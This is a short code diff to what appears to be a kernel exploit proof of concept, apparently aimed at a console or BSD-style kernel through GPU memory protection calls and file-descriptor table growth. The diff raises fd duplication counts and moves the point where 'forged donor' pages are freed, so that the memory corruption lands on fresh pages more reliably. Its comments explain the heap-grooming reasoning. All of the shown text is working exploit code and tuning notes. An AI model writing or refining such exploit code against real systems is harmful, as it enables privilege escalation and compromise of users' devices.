@@ -29,8 +29,8 @@ const P756_SHMBIG = 0x200000;
 const P756_GC_SUBMIT = 0xc0108102;
 const P756_PAT = 0x4141414141414141n;
 const P756_PRE_TOTAL = 4000;
-const P756_POST_TOTAL = 4220;
-const P756_TOTAL_DUPS = P756_PRE_TOTAL + P756_POST_TOTAL; // 8220
+const P756_POST_TOTAL = 5218;
+const P756_TOTAL_DUPS = P756_PRE_TOTAL + P756_POST_TOTAL; // 9218 (POST bumped for aggressive donor-freshness)
 const P756_REFERENCE_FIRST_DUP = 14; // fat/fat-like boots start at firstDup=17; fdAlign compensates the 3-fd offset
 const P756_CLOSE_PER_ROUND = 690;
 const P756_FAKE_FLAGS = 0x1234567b;
@@ -715,11 +715,11 @@ function poc_run() {
   if (R === 9) {
     if (q.stop) return [p756E()];
     const calls = [];
-    // Donor-freshness fix (GrumpyImpala): free the forged donors just BEFORE the 5120->10240
-    // fdgrowtable boundary, not ~1025 dups early. Net-zero: d9a+d9b still = 680, so lastDup
-    // and every downstream round are identical; only the free timing moves (staleness 1025->~447).
-    // This makes the growth land on FRESH donor pages (p24 falls to 0-6) -> ready=1 converts to hit.
-    calls.push({ raw: p756DupRaw(t, q.zeroFd, 660), tag: 'd9a' });
+    // Donor-freshness fix (GrumpyImpala AGGRESSIVE): free the forged donors just UNDER the 5120
+    // fdgrowtable boundary so the decisive growth fires ~27 dups later on FRESH donor pages
+    // (staleness 1025->~27, vs 447 for the net-zero variant that under-delivered at p24~18).
+    // d9a=1080 keeps preEndFd(4013)+d9a < boundary; paired POST_TOTAL=5218 keeps closeEnabled valid.
+    calls.push({ raw: p756DupRaw(t, q.zeroFd, 1080), tag: 'd9a' });
     calls.push(p756S(74, [P756_P, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R], 'mprotectCOW'));
     calls.push(p756S(74, [P756_P, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R | P756_PROT_GPU_W], 'mprotectGPUW'));
     calls.push(p756S(480, [q.shmFd, 0], 'trunc0'));
